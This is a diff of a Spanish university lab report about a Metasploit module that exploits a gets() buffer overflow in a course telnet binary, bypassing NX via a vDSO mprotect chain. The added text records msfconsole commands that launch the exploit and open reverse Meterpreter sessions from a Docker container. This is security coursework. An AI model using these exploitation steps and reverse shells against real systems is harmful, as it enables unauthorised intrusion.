@@ -1,6 +1,6 @@
 # Parte 3 — Módulo de Metasploit para `telnetd4.32.bin`
 
-**Estado: módulo completo, funcional y verificado en local con `shell_reverse_tcp` y con Meterpreter.**
+**Estado: módulo completo, funcional y verificado — en local con `shell_reverse_tcp` y Meterpreter, y en una instalación limpia de Metasploit (contenedor Docker oficial).**
 
 Módulo de explotación para Metasploit Framework (`ssi18_telnetd_bof.rb`) que porta la vulnerabilidad explotada manualmente en la Parte 2 (`verifyUserPass`, `gets()` sin límite, offset 372, sin canario) a un módulo genérico en el payload, saltándose NX.
 
@@ -124,16 +124,32 @@ shell   -> Process creado, shell interactiva funcional dentro de la sesión Mete
 
 Requisito del enunciado (*"verificar su funcionamiento utilizando, al menos, el payload Meterpreter"*) cumplido.
 
+### 5.5. Validación en instalación limpia de Metasploit (Docker)
+
+Para comprobar que el módulo no depende de nada específico de este entorno de desarrollo (WSL), se validó dentro del contenedor Docker oficial `metasploitframework/metasploit-framework`, montando únicamente el fichero `.rb` del módulo (sin ningún otro fichero del proyecto):
+
+```
+loadpath /modulo
+use exploit/linux/misc/ssi18_telnetd_bof
+set RHOSTS <IP del host> ; set RPORT 4321
+set LHOST <IP del host> ; set LPORT 5555
+exploit -z -j
+sessions -l
+```
+
+Resultado: sesión Meterpreter abierta y estable, confirmada de nuevo con `sysinfo`/`getuid`. Un detalle encontrado en esta validación: con la red por defecto de Docker (`bridge`, con NAT) la sesión se abría y moría igual que el problema de `socat` descrito en 4.4; lanzando el contenedor con `--network host` (sin NAT) la sesión quedó estable. Es, de nuevo, una particularidad del entorno de prueba, no del exploit.
+
+> Nota: `search ssi18` no siempre encuentra el módulo recién cargado con `loadpath` dentro de este contenedor (problema conocido de caché de metadatos de Metasploit, no del módulo); si pasa, usar directamente `use exploit/linux/misc/ssi18_telnetd_bof`, que sí funciona.
+
 ---
 
 ## 6. Pendiente
 
-- Validar el módulo en una instalación limpia de Metasploit (otra máquina o reinstalación), tal como exige el enunciado, para comprobar que no depende de nada específico de este entorno de desarrollo (WSL).
-- Probar contra el servidor remoto real (`10.6.31.40:4218`) si hay acceso de red desde una máquina del laboratorio — desde WSL da `ConnectionTimeout` al no tener ruta a la red de la universidad.
+- Probar contra el servidor remoto real (`10.6.31.40:4218`) — no se ha hecho porque el enunciado **no lo exige** para esta parte (solo para la Parte 2); además desde WSL da `ConnectionTimeout` al no tener ruta a la red de la universidad.
 - Opcional: `check()` solo detecta el banner `"User: "`, es simple pero suficiente; no se ha hecho fingerprinting adicional.
 
 ---
 
 ## 7. Conclusión
 
-El módulo (`ssi18_telnetd_bof.rb`) explota correctamente la vulnerabilidad de `verifyUserPass`, evita NX con una cadena ret2libc de una sola llamada vía vDSO (`mprotect` + gadget de limpieza) seguida de una llamada normal a `gets()` para alojar el payload, y soporta cualquier payload Linux/x86 de Metasploit. Verificado funcional de extremo a extremo tanto con `shell_reverse_tcp` como con `meterpreter/reverse_tcp` en pruebas locales con `socat`. El hallazgo más relevante del proceso fue identificar que `socat` mataba el proceso explotado al cerrar la conexión original, resuelto con `PrependFork`.
+El módulo (`ssi18_telnetd_bof.rb`) explota correctamente la vulnerabilidad de `verifyUserPass`, evita NX con una cadena ret2libc de una sola llamada vía vDSO (`mprotect` + gadget de limpieza) seguida de una llamada normal a `gets()` para alojar el payload, y soporta cualquier payload Linux/x86 de Metasploit. Verificado funcional de extremo a extremo tanto con `shell_reverse_tcp` como con `meterpreter/reverse_tcp` en pruebas locales con `socat`, y validado además en una instalación de Metasploit limpia e independiente (contenedor Docker oficial). El hallazgo más relevante del proceso fue identificar que `socat` (y, de forma análoga, el NAT por defecto de Docker) mataba el proceso o la sesión explotada al cerrar la conexión original, resuelto con `PrependFork` y, en Docker, con `--network host`.
